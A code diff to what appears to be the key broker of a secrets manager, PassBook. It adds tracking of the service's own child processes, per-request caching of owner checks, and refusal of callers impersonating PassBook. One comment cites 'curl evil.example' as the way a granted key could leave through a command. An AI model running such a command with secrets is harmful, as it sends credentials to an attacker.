@@ -409,10 +409,7 @@ def _ping_phone(root: Path) -> None:
     if os.environ.get("PASSBOOK_NO_NOTIFY"):
         return
     try:
-        cli = Path(__file__).with_name("passbook_cli.py")
-        subprocess.Popen([sys.executable, str(cli), "phone", "ping"], stdin=subprocess.DEVNULL,
-                         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-                         env={**os.environ, "HIVE_HOME": str(root)} if os.environ.get("HIVE_HOME") else None)
+        _start_own(["phone", "ping"], root if os.environ.get("HIVE_HOME") else None)
     except (OSError, subprocess.SubprocessError):
         pass
 
@@ -1371,7 +1368,7 @@ def _kept_entry(key: str, item: Mapping[str, Any], policy: Mapping[str, Any]) ->
 def _guard_commands(allowed: list[str], refused: list, command: Sequence[str], policy: Mapping[str, Any], *,
                     app: str, reason: str, workspace: str, project: str, root: Path | None,
                     payload: Mapping[str, Any], caller: Mapping[str, Any] | None,
-                    waiting: Callable[[list[str]], Any] | None = None) -> list[str]:
+                    waiting: Callable[[list[str]], Any] | None = None, own_work: bool = False) -> list[str]:
     """The second bound on a run: a guarded key goes only into a command its owner has allowed.
 
     Allowed means its guard names the command, or the owner gave this agent a span for the key that is still
@@ -1390,6 +1387,8 @@ def _guard_commands(allowed: list[str], refused: list, command: Sequence[str], p
     are added to `refused` with the reason.
     """
     import passbook_grant
+    if own_work:  # PassBook's own sealed command, not one somebody wrote: there is no command to ask about
+        return list(allowed)
     agent = _agent_of(payload)
     keeping, unbound, line, said = [], [], "", {}
     for key in allowed:
@@ -2697,9 +2696,53 @@ def _resolve_values(keys: Iterable[str], *, workspace: str = "", root: Path | No
 _MANAGED_OWNER_REFUSAL = "This key's owning workspace requires a verified connection."
 
 
-def _started_by(caller: Mapping[str, Any] | None, requirement: str) -> bool:
-    """Whether a process the system vouches for as `requirement` is above this caller. False wherever signatures
-    cannot be asked about. Asked of the running processes, never of anything the caller says about itself."""
+_OWN_CHILDREN: dict[int, subprocess.Popen] = {}
+_OWN_CHILDREN_LOCK = threading.Lock()
+
+
+def _start_own(words: Sequence[str], home: Path | None) -> subprocess.Popen:
+    """Run PassBook's own command line for this service's own work, and remember the process as ours (`_is_ours`).
+
+    The service is started by the system, not by the app, so nothing above its children is the app: the hourly
+    reading for balance alerts and the phone's ping were strangers, and asked for the keys they need. Held under the
+    lock until it is remembered, so its first request cannot arrive before that."""
+    env = access.without_agent_markers(os.environ)
+    if home is not None:
+        env["HIVE_HOME"] = str(home)
+    for inherited in ("PASSBOOK_GRANT", "PASSBOOK_REASON"):
+        env.pop(inherited, None)
+    with _OWN_CHILDREN_LOCK:
+        for pid in [pid for pid, child in _OWN_CHILDREN.items() if child.poll() is not None]:
+            del _OWN_CHILDREN[pid]
+        child = subprocess.Popen([sys.executable, str(Path(__file__).with_name("passbook_cli.py")), *words], env=env,
+                                 stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        _OWN_CHILDREN[child.pid] = child
+    return child
+
+
+def _is_own_child(caller: Mapping[str, Any] | None) -> bool:
+    """Whether this service started the caller for its own work (`_start_own`), and it is still running."""
+    with _OWN_CHILDREN_LOCK:
+        child = _OWN_CHILDREN.get(int((caller or {}).get("pid") or 0))
+        return child is not None and child.poll() is None
+
+
+def _is_ours(caller: Mapping[str, Any] | None) -> bool:
+    """Whether the caller is PassBook's own command line, started by the signed app or by this service.
+
+    Started by it directly. What runs further down is not ours: the window's Rotate runs the commands attached to a
+    key's services, which anybody may have written."""
+    try:
+        import passbook_peer
+    except ImportError:
+        return _is_own_child(caller)
+    return _is_own_child(caller) or _started_by(caller, passbook_peer.PASSBOOK_APP, directly=True)
+
+
+def _started_by(caller: Mapping[str, Any] | None, requirement: str, *, directly: bool = False) -> bool:
+    """Whether a process the system vouches for as `requirement` is above this caller (`directly`: is the one just
+    above it). False wherever signatures cannot be asked about. Asked of the running processes, never of anything the
+    caller says about itself."""
     pid = int((caller or {}).get("pid") or 0)
     if not pid:
         return False
@@ -2710,9 +2753,13 @@ def _started_by(caller: Mapping[str, Any] | None, requirement: str) -> bool:
         return False
     if passbook_peer.satisfies(os.getpid(), passbook_peer.PASSBOOK_APP) is None:
         return False
-    parents = passbook_lineage.table()
-    return any(passbook_peer.satisfies(process, requirement) is True
-               for process in passbook_lineage.chain(pid, parents)[1:])
+    # Looked up once for a caller, which is one process: a second look can only differ by failing (`_linked_once`).
+    above = (caller or {}).get("_above")
+    if not above:
+        above = passbook_lineage.chain(pid, passbook_lineage.table())[1:]
+        if isinstance(caller, dict):
+            caller["_above"] = above
+    return any(passbook_peer.satisfies(process, requirement) is True for process in above[:1 if directly else None])
 
 
 def _linked_owner(caller: Mapping[str, Any] | None, workspace: str, root: Path | None) -> str:
@@ -2732,7 +2779,7 @@ def _linked_owner(caller: Mapping[str, Any] | None, workspace: str, root: Path |
         import passbook_peer
     except ImportError:
         return ""
-    if _started_by(caller, passbook_peer.PASSBOOK_APP):
+    if _is_own_child(caller) or _started_by(caller, passbook_peer.PASSBOOK_APP):
         return "PassBook"
     if not _started_by(caller, passbook_peer.HIVEMINDOS_APP):
         return ""
@@ -2748,15 +2795,91 @@ def _linked_owner(caller: Mapping[str, Any] | None, workspace: str, root: Path |
     return "HivemindOS" if connected else ""
 
 
+def _linked_once(caller: Mapping[str, Any] | None, workspace: str, root: Path | None) -> Callable[[], str]:
+    """`_linked_owner` for one request, looked up when first needed and then the same for every key in it.
+
+    It was asked again for each key. One request is one process, so 47 answers could only differ by mistake, and on
+    2027-01-01 one did: PassBook's hourly balances were read for 46 keys and Liam was asked for the 47th, by name,
+    as if by a stranger ("it's going to make people think that someone's trying to imitate the passbook").
+    """
+    said: list[str] = []
+
+    def linked() -> str:
+        if not said:
+            said.append(_linked_owner(caller, workspace, root))
+        return said[0]
+    return linked
+
+
+# What PassBook does with a key for its own features, in the reasons its command line gives (passbook_cli
+# BALANCES_REASON, ACCOUNT_REASON, STALE_REASON, PING_REASON; passbook_alerts REASON; passbook_github;
+# passbook_oauth). A reason is a claim, so it counts only from PassBook's own process (`_is_ours`).
+#
+# Every one of these uses the key where it belongs and gives nobody a copy. What does give one (showing or copying a
+# key, an export, a backup, another machine, a service's own command) is not here. The window is not asked for those
+# either (`_linked_owner`), unless the owner set the key to "ask", and then that card is what they set it for: an
+# agent can make an invite for another machine, and the open window completes it.
+OWN_WORK = frozenset({"read service balances", "look up which account owns a key", "find copies of replaced keys",
+                      "send balance alerts", "tell your phone a request is waiting", "use the GitHub connection",
+                      "GitHub secrets", "client secret"})
+OWN_WORK_ON = ("sign-in ",)  # and which one
+
+
+def _is_own_work(payload: Mapping[str, Any], caller: Mapping[str, Any] | None) -> bool:
+    """Whether this is PassBook doing PassBook's own work, which asks nobody. "Never" is still never."""
+    reason = str(payload.get("reason") or "")
+    return (reason in OWN_WORK or reason.startswith(OWN_WORK_ON)) and not _agent_of(payload) and _is_ours(caller)
+
+
+def _is_own_name(name: Any) -> bool:
+    return re.sub(r"[^a-z0-9]", "", str(name or "").casefold()) in {"passbook", "passbookapp"}
+
+
+BORROWED_NAME = "Only the PassBook app itself may ask as PassBook, and this request did not come from it."
+
+
+def _borrows_our_name(payload: Mapping[str, Any], caller: Mapping[str, Any] | None) -> bool:
+    """Whether a caller asks for keys under PassBook's own name without being started by the PassBook app.
+
+    A card saying PassBook wants a key is the one an impostor would choose. PassBook never needs one (`_is_own_work`),
+    so nothing gets one: such a request is refused, with no card. Judged only where this service is itself the signed
+    app's, since a build signed by somebody else cannot tell its own app from a stranger's.
+    """
+    agent = _agent_of(payload)
+    shown = agent or str(payload.get("app") or "")
+    if not _is_own_name(shown):
+        return False
+    try:
+        import passbook_peer
+        ours = passbook_peer.satisfies(os.getpid(), passbook_peer.requirement_for_team(passbook_peer.PASSBOOK_TEAM))
+    except ImportError:
+        return False
+    born = _placed(payload)
+    if ours is not True or (born is not None and _is_own_name(born.get("app"))):
+        return False  # `born`: this service started it for PassBook, with a token nobody else can have
+    return bool(agent) or not _is_ours(caller)
+
+
+def _refuse_borrowed_name(payload: Mapping[str, Any], root: Path | None) -> dict[str, Any]:
+    """The answer to `_borrows_our_name`, in the shape each operation's caller reads, and the row that records it."""
+    keys = sorted({str(key).strip() for key in (payload.get("keys") or []) if str(key).strip()})
+    _record("denied", keys or ["*"], app="not PassBook", granted=False, workspace=str(payload.get("workspace") or ""),
+            reason=f"asked as {str(payload.get('app') or '')[:40]!r}, and is not the PassBook app", root=root)
+    said = {"denied": keys, "why": {key: BORROWED_NAME for key in keys}}
+    if payload.get("op") == "request":
+        return {"ok": True, "granted": {}, "missing": [], **said}  # "not ok" reads as "no service" there
+    return {"ok": False, "error": BORROWED_NAME, **said}
+
+
 def _owner_only(verdict: Mapping[str, Any], app: str, key: str, *, root: Path | None,
-                workspace: str, agent: str, caller: Mapping[str, Any] | None = None) -> Mapping[str, Any]:
+                workspace: str, agent: str, linked: Callable[[], str] | None = None) -> Mapping[str, Any]:
     """A key only its owner's own answer lets through: a `passbook use` operation, or a key of a store connected to
     an app. A rule written for commands ("always") is not that answer; a span the owner picked on the request card
     (`access.session_covers`) is. A refusal the owner set stays a refusal. The owner's own signed apps, PassBook
     and a connected HivemindOS, are not asked (`_linked_owner`); an agent is, wherever it runs."""
     if verdict["outcome"] != "grant" or verdict.get("session"):
         return verdict
-    if not agent and _linked_owner(caller, workspace, root):
+    if not agent and linked is not None and linked():
         return verdict
     covered = access.session_covers(app, key, root=root, workspace=workspace, agent=agent)
     return verdict if covered else {"outcome": "ask"}
@@ -3192,7 +3315,8 @@ def _decide_many(keys: Iterable[str], *, app: str, policy: Mapping[str, Any],
                  command_sha: str = "", operation: bool = False, exact_action: str = "",
                  once_only: bool = False,
                  also_send: dict[str, Any] | None = None,
-                 named: bool = True) -> tuple[list[str], list[tuple[str, str]]]:
+                 named: bool = True, linked: Callable[[], str] | None = None,
+                 own_work: bool = False) -> tuple[list[str], list[tuple[str, str]]]:
     """Run every key past the same decision point `request` uses.
 
     Shared so that spawning cannot become a way around a bound that a plain read
@@ -3211,8 +3335,11 @@ def _decide_many(keys: Iterable[str], *, app: str, policy: Mapping[str, Any],
     about. It gets what needs no answer, and the rest is left out with `UNNAMED_WHY`, which tells it to ask for
     them by name. The card for "everything" listed every key in the store, 659 of them for the collector, and
     nobody can answer that card well. Liam, 2026-12-18: hive-env-run "is also asking me for all of my keys".
+
+    `own_work` is PassBook's own app at PassBook's own work (`_is_own_work`): what would be asked is let through.
     """
     connected = set() if operation else _managed_owned_names(workspace, root)
+    linked = linked or _linked_once(caller, workspace, root)
     allowed, refused, asked = [], [], []
     for key in keys:
         verdict = access.decide_key(app, key, policy, root=root,
@@ -3220,7 +3347,9 @@ def _decide_many(keys: Iterable[str], *, app: str, policy: Mapping[str, Any],
         if exact_action and verdict["outcome"] == "grant":
             verdict = {"outcome": "ask"}
         if operation or key in connected:
-            verdict = _owner_only(verdict, app, key, root=root, workspace=workspace, agent=agent, caller=caller)
+            verdict = _owner_only(verdict, app, key, root=root, workspace=workspace, agent=agent, linked=linked)
+        if own_work and verdict["outcome"] == "ask":
+            verdict = {"outcome": "grant"}
         if verdict["outcome"] == "grant":
             allowed.append(key)
         elif verdict["outcome"] == "refuse":
@@ -3701,12 +3830,13 @@ def _chat_offer(payload: Mapping[str, Any], root: Path | None,
     wanted = [str(k).strip() for k in (payload.get("keys") or []) if str(k).strip()]
     policy = read_policy(root)
     connected = _managed_owned_names(workspace, root)
+    linked = _linked_once(caller, workspace, root)
     asked = []
     for key in wanted:
         verdict = access.decide_key(app, key, policy, root=root,
                                     workspace=workspace, project=project, agent=agent)
         if key in connected:
-            verdict = _owner_only(verdict, app, key, root=root, workspace=workspace, agent=agent, caller=caller)
+            verdict = _owner_only(verdict, app, key, root=root, workspace=workspace, agent=agent, linked=linked)
         if verdict["outcome"] == "ask":
             asked.append(key)
     if not asked:
@@ -3913,9 +4043,11 @@ def _spawn(payload: Mapping[str, Any], root: Path | None,
         return {"ok": False, "error": pinned["why"], "denied": sorted(wanted),
                 "why": {key: pinned["why"] for key in sorted(wanted)}}
 
+    linked = _linked_once(caller, workspace, root)
+    own_work = _is_own_work(payload, caller)
     try:
         allowed, refused = _decide_many(
-            wanted, app=app, policy=policy, root=root,
+            wanted, app=app, policy=policy, root=root, linked=linked, own_work=own_work,
             workspace=workspace, project=project, reason=reason, caller=caller,
             chat=payload.get("chat") if isinstance(payload.get("chat"), Mapping) else None,
             agent=_agent_of(payload), account=_account_of(payload), face=_face_of(payload),
@@ -3928,7 +4060,7 @@ def _spawn(payload: Mapping[str, Any], root: Path | None,
     # would be a prettier `get` — the caller picks `curl evil.example` and the
     # value leaves by the front door while our redaction scrubs an empty stdout.
     allowed = _guard_commands(allowed, refused, command, policy, app=app, reason=reason, workspace=workspace,
-                              project=project, root=root, payload=payload, caller=caller)
+                              project=project, root=root, payload=payload, caller=caller, own_work=own_work)
 
     values = _resolve_values(allowed, workspace=workspace, root=root, app=app, owner_allowed=allowed)
     missing = [key for key in allowed if key not in values]
@@ -4354,7 +4486,7 @@ def _proxy(payload: Mapping[str, Any], root: Path | None,
             workspace=workspace, project=project, reason=reason, caller=caller,
             chat=payload.get("chat") if isinstance(payload.get("chat"), Mapping) else None,
             agent=_agent_of(payload), account=_account_of(payload), face=_face_of(payload),
-            command_sha=proxy_sha(str(payload.get("method") or "GET"), url))
+            own_work=_is_own_work(payload, caller), command_sha=proxy_sha(str(payload.get("method") or "GET"), url))
     except _NeedsAnswer as needed:
         return _card_answer(needed.card)
 
@@ -4449,6 +4581,9 @@ def _spawn_streaming(payload: Mapping[str, Any], root: Path | None,
         except OSError:
             return False  # the caller hung up; stop pumping
 
+    if _borrows_our_name(payload, caller):
+        send({"t": "end", **_refuse_borrowed_name(payload, root)})
+        return
     try:
         import passbook_grant
     except ImportError:
@@ -4481,8 +4616,10 @@ def _spawn_streaming(payload: Mapping[str, Any], root: Path | None,
         return
 
     chat = payload.get("chat") if isinstance(payload.get("chat"), Mapping) else None
+    linked = _linked_once(caller, workspace, root)
+    own_work = _is_own_work(payload, caller)
     allowed, refused = _decide_many(
-        wanted, app=app, policy=policy, root=root,
+        wanted, app=app, policy=policy, root=root, linked=linked, own_work=own_work,
         workspace=workspace, project=project, reason=reason, caller=caller,
         agent=_agent_of(payload), account=_account_of(payload), face=_face_of(payload),
         # Only a ticket rides on a streamed run (the run after an Allow in Claude Code's
@@ -4498,7 +4635,7 @@ def _spawn_streaming(payload: Mapping[str, Any], root: Path | None,
             "They answer in PassBook or on their phone.\n")}))
     allowed = _guard_commands(
         allowed, refused, command, policy, app=app, reason=reason, workspace=workspace, project=project,
-        root=root, payload=payload, caller=caller,
+        root=root, payload=payload, caller=caller, own_work=own_work,
         waiting=lambda keys: send({"t": "err", "d": (
             f"PassBook: waiting for the owner to allow {', '.join(keys)} into this command. "
             "They answer in PassBook or on their phone.\n")}))
@@ -4638,12 +4775,12 @@ def _keep_balances_watched(root: Path | None) -> None:
             import passbook_balances
             target = store_root(root)
             if passbook_balances.settings(target)["enabled"] and passbook_alerts.settings(target)["on"]:
-                env = dict(os.environ) if root is None else {**os.environ, "HIVE_HOME": str(target)}
-                for inherited in ("PASSBOOK_GRANT", "PASSBOOK_REASON"):
-                    env.pop(inherited, None)
-                subprocess.run([sys.executable, str(Path(__file__).with_name("passbook_cli.py")), "balances", "--json",
-                                "--app", "passbook-alerts"], env=env, stdin=subprocess.DEVNULL,
-                               stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=600, check=False)
+                reading = _start_own(["balances", "--json", "--app", "passbook-alerts"], None if root is None else target)
+                try:
+                    reading.wait(timeout=600)
+                except subprocess.TimeoutExpired:
+                    reading.kill()
+                    reading.wait()
         except Exception as exc:  # noqa: BLE001 - a failed reading must never take the broker down
             print(f"balance watch failed: {type(exc).__name__}", file=sys.stderr)
         if _STOPPING.wait(BALANCE_WATCH_SECONDS):
@@ -5141,6 +5278,8 @@ def _handle(payload: Mapping[str, Any], root: Path | None = None,
     if operation in {"request", "spawn", "proxy"} and _is_own_scan(caller):
         # PassBook's own upkeep has one way to a key (`_scan_step`), and it is not one that asks.
         return {"ok": False, "error": "PassBook's own scan does not ask for keys"}
+    if operation in {"request", "spawn", "proxy", "chat_offer"} and _borrows_our_name(payload, caller):
+        return _refuse_borrowed_name(payload, root)
     if operation == "agent_approve":
         return _agent_approve(payload, root, caller)
     if operation == "agent_share":
@@ -5304,6 +5443,8 @@ def _handle(payload: Mapping[str, Any], root: Path | None = None,
 
     connected = _managed_owned_names(asking_workspace, root)
     agent = _agent_of(payload)
+    linked = _linked_once(caller, asking_workspace, root)
+    own_work = _is_own_work(payload, caller)
     # A process this broker started is asking for what it was started with. Its
     # owner already answered for those keys when the command was allowed to run,
     # so it is not asked a second time for each one the command then reads.
@@ -5315,12 +5456,12 @@ def _handle(payload: Mapping[str, Any], root: Path | None = None,
         verdict = access.decide_key(app, key, policy, root=root,
                                     workspace=asking_workspace, project=asking_project, agent=agent)
         if key in connected:
-            verdict = _owner_only(verdict, app, key, root=root, workspace=asking_workspace, agent=agent, caller=caller)
+            verdict = _owner_only(verdict, app, key, root=root, workspace=asking_workspace, agent=agent, linked=linked)
         if verdict["outcome"] == "grant":
             allowed.append(key)
         elif verdict["outcome"] == "refuse":
             refused.append((key, verdict["why"]))
-        elif key in born_with:
+        elif key in born_with or own_work:
             allowed.append(key)
         else:
             asked.append(key)
